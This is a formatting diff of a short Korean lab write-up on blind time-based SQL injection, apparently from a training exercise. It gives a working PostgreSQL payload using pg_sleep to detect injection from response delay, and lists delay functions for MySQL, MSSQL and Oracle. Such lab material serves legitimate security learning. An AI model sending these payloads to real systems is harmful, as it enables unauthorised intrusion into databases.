@@ -7,14 +7,19 @@
 > 테이블·컬럼명, 컬럼 수는 인스턴스마다 다를 수 있으니 직접 확인하며 값을 맞추세요.
 
 ## 목표
+
 응답 내용·코드에 아무 차이가 없을 때, **응답 시간**으로 인젝션 가능 여부를 확인한다.
 
 ## 풀이
+
 PostgreSQL에서 `pg_sleep` 으로 지연을 건다.
+
 ```
 xyz'||pg_sleep(10)--
 ```
+
 응답이 10초 늦게 오면 인젝션이 실행된 것이다.
 
 ## 포인트
+
 - DB별 지연 함수: PostgreSQL `pg_sleep(10)`, MySQL `SLEEP(10)`, MSSQL `WAITFOR DELAY '0:0:10'`, Oracle `dbms_pipe.receive_message(('a'),10)`.
